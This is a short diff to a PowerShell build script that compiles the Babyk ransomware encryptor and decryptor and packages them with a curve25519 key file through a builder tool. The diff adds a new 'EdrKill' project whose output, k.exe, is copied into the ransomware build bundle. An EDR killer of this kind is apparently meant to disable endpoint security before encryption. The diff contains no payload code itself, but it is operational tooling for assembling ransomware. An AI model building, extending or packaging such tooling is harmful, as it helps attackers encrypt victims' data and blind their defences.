@@ -83,6 +83,7 @@ if ($Stage -eq 'build') {
 
   Build "$R\windows\Babyk\Babyk.vcxproj" "$R\windows\Babyk\x64\Release\e.exe" "$R\windows\builder\e_win.bin"
   Build "$R\windows\Decryptor\Decryptor.vcxproj" "$R\windows\Decryptor\x64\Release\d.exe" "$R\windows\builder\d_win.bin"
+  Build "$R\windows\EdrKill\EdrKill.vcxproj" "$R\windows\EdrKill\x64\Release\k.exe" "$R\windows\builder\k_win.bin"
 
   function Has([byte[]]$hay,[byte[]]$needle) {
     $lim = $hay.Length - $needle.Length
@@ -126,7 +127,8 @@ if ($Stage -eq 'build') {
   Push-Location "$R\windows\builder"
   "`r`n" | &  '.\x64\Release\builder.exe' $KOB_B
   Pop-Location
-  foreach ($f in @("$KOB_B\e_win.exe","$KOB_B\d_win.exe","$KOB_B\ks.curve25519")) {
+  Copy-Item "$R\windows\builder\k_win.bin" "$KOB_B\k_win.exe" -Force
+foreach ($f in @("$KOB_B\e_win.exe","$KOB_B\d_win.exe","$KOB_B\ks.curve25519")) {
     if (-not (Test-Path $f)) { throw "builder produced no $f" }
   }
   Write-Host ''
